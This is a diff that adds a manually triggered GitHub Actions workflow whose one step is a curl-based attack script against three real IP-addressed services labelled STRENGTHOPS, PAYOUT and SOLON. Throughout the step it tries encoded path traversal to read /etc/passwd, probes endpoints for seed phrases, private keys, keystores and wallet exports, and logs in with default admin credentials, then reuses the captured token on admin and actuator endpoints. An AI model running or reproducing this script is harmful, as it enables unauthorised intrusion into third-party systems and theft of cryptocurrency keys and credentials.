@@ -1,0 +1,43 @@
+name: egress10
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        run: |
+          echo "########## STRENGTHOPS 46.226.166.130:8300"
+          S=http://46.226.166.130:8300
+          echo "===== openapi"
+          curl -sk --noproxy '*' -m 20 -o - -w "\n[code %{http_code} size %{size_download}]\n" "$S/openapi.json" | head -c 30000; echo
+          echo "===== root"
+          curl -sk --noproxy '*' -m 15 -o - -w "\n[code %{http_code} size %{size_download}]\n" "$S/" | head -c 1500; echo
+          echo "===== wordlists traversal"
+          for p in "zzq.json" "../../../../etc/passwd" "..%2f..%2f..%2f..%2fetc%2fpasswd" "..%2F..%2F..%2F..%2Fetc%2Fpasswd" "%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd" "....//....//....//....//etc/passwd" "..%252f..%252f..%252f..%252fetc%252fpasswd" "/etc/passwd"; do
+            echo "--- [$p]"
+            curl -sk --noproxy '*' -m 15 -o - -w "\n[code %{http_code} size %{size_download}]\n" "$S/wordlists/$p" | head -c 1200
+          done
+          echo "===== paste and jobs"
+          for p in "/api/paste/seeds" "/api/paste/private_keys" "/api/paste/mnemonics" "/api/jobs" "/api/results" "/api/status" "/api/health" "/api/config" "/api/wordlists"; do
+            echo "--- $p"
+            curl -sk --noproxy '*' -m 15 -o - -w "\n[code %{http_code} size %{size_download}]\n" "$S$p" | head -c 2000
+          done
+          echo "########## PAYOUT 45.76.149.22:8090"
+          P=http://45.76.149.22:8090
+          for p in "/api/me" "/api/engine/balances" "/api/engine/config" "/api/engine/keystore" "/api/wallets" "/api/transfers" "/api/queue" "/api/users" "/api/settings" "/api/audit" "/api/summary" "/api/version" "/health" "/openapi.json"; do
+            echo "--- $p"
+            curl -sk --noproxy '*' -m 15 -o - -w "\n[code %{http_code} size %{size_download}]\n" "$P$p" | head -c 1500
+          done
+          echo "########## SOLON 161.118.226.176:8080"
+          B=http://161.118.226.176:8080
+          echo "===== login"
+          curl -sk --noproxy '*' -m 15 -D - -H 'Content-Type: application/json' -X POST -d '{"username":"admin","password":"admin123"}' "$B/api/auth/login" | tee /tmp/login.txt | head -c 3000; echo
+          TOK=$(grep -oE '"token"[[:space:]]*:[[:space:]]*"[^"]+"' /tmp/login.txt | head -1 | sed -E 's/.*"([^"]+)"$/\1/')
+          echo "TOKENLEN=${#TOK}"
+          for p in "/api/user/info" "/api/user" "/api/wallet" "/api/wallet/list" "/api/wallet/export" "/api/admin/user" "/actuator" "/actuator/env" "/actuator/health" "/api/health" "/"; do
+            echo "--- $p"
+            curl -sk --noproxy '*' -m 15 -H "Authorization: Bearer $TOK" -o - -w "\n[code %{http_code} size %{size_download}]\n" "$B$p" | head -c 1500
+          done
+          echo "===== done"
